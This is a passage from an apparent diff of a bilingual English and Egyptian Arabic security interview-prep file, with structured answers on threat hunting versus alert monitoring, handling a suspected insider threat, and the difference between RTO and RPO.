+S: الـ Monitoring بيرد على alerts بتطلعها rules موجودة. الـ Threat hunting بيدوّر بشكل استباقي على مهاجمين الـ rules فوّتتهم، ويبدأ من hypothesis.
+T: :: Alert monitoring :: Threat hunting
+T: البداية :: rule بتضرب :: hypothesis، غالبًا من threat intel أو technique في الـ ATT&CK
+T: العقلية :: رد فعل :: استباقي
+T: مثال :: "alert brute-force على الـ VPN" :: "ممكن المهاجمين بيستخدموا scheduled tasks للـ persistence على السيرفرات"
+T: النتيجة :: alert اتقفل أو اتعمله escalate :: finding، أو إثبات إن الثغرة مغطية، ومعاها detection rule جديدة
+P: دورة الـ Hunting :: Hypothesis ← دوّر في الـ data ← حقق في اللي لقيته ← حوّله لـ detection أوتوماتيك.
+M: إنك تسمّي أي بحث يدوي "hunting". من غير hypothesis ونتيجة محددة، ده مجرد تقليب في الـ logs.
+
+@@ 30c74c94
+TIP: Say you'd involve HR and legal early and keep it need-to-know. That's what the question tests.
+S: Quietly and by the book: involve HR and legal early, work only from log evidence, keep it need-to-know, and never tip the person off.
+P: Involve early :: Your manager, HR and legal, because it concerns a person and their rights, not just a host.
+P: Evidence :: Access outside the role, unusual downloads or printing, USB use, uploads to personal cloud, activity after a resignation notice.
+P: Handle carefully :: Need-to-know only, proper evidence preservation, and no confronting the person yourself.
+P: Stay objective :: Many insider incidents are negligent mistakes rather than malicious acts.
+M: Starting to look through an employee's mailbox or files on your own. Without approval it can break policy and law, and ruin the case.
+-- ar
+TIP: قول إنك هتدخّل الـ HR والـ legal بدري وتخلّيها need-to-know. ده اللي السؤال بيختبره.
+S: بهدوء وبالأصول: دخّل الـ HR والـ legal بدري، واشتغل من أدلة الـ logs بس، وخلّيها need-to-know، وعمرك ما تنبّه الشخص.
+P: دخّلهم بدري :: المدير بتاعك والـ HR والـ legal، لأنها عن شخص وحقوقه، مش جهاز بس.
+P: الأدلة :: وصول لحاجات بره دوره، وتنزيل أو طباعة غريبة، واستخدام USB، ورفع على cloud شخصي، ونشاط بعد ما قدّم استقالته.
+P: اتعامل بحرص :: need-to-know بس، وحفظ الأدلة صح، ومتواجهش الشخص بنفسك.
+P: خليك موضوعي :: كتير من الـ insider incidents بتكون أخطاء إهمال مش أفعال خبيثة.
+M: إنك تبدأ تقلّب في الـ mailbox أو ملفات موظف من نفسك. من غير موافقة ده ممكن يخالف الـ policy والقانون ويبوّظ القضية.
+
+@@ 98552599
+TIP: Explain RPO with a number; it's the one people mix up with RTO.
+S: RTO is how long a service can be down. RPO is how much data, measured in time, you can afford to lose.
+T: :: RTO (Recovery Time Objective) :: RPO (Recovery Point Objective)
+T: Question :: How fast must it be back? :: How much recent data can we lose?
+T: Example :: Online store back within 2 hours :: RPO of 4 hours → back up or replicate at least every 4 hours
+T: Drives :: Redundancy, failover, DR site :: Backup frequency, replication
+P: Who sets them :: The business, per system, based on the cost of downtime and of lost data; IT designs to meet them.
+M: Swapping the two. A simple way to remember: Point = a point in the past you go back to; Time = time until you're running again.
+-- ar
+TIP: اشرح الـ RPO برقم، ده اللي الناس بتلخبطه مع الـ RTO.
+S: الـ RTO هو الخدمة ممكن تفضل واقفة قد إيه. والـ RPO هو قد إيه data، محسوبة بالوقت، تقدر تستحمل تخسرها.
+T: :: RTO (Recovery Time Objective) :: RPO (Recovery Point Objective)
+T: السؤال :: لازم ترجع بسرعة قد إيه؟ :: نقدر نخسر قد إيه من آخر data؟
+T: مثال :: المتجر الأونلاين يرجع خلال ساعتين :: RPO 4 ساعات ← backup أو replication كل 4 ساعات على الأقل
+T: بيحدد :: الـ Redundancy والـ failover والـ DR site :: معدل الـ backup والـ replication
+P: مين بيحددهم :: الـ business، لكل نظام، على حسب تكلفة التوقف وتكلفة الـ data اللي هتضيع، والـ IT بيصمم عشان يحققهم.
+M: إنك تبدّل الاتنين. طريقة سهلة تفتكر: Point = نقطة في الماضي بترجعلها، وTime = الوقت لحد ما ترجع تشتغل.
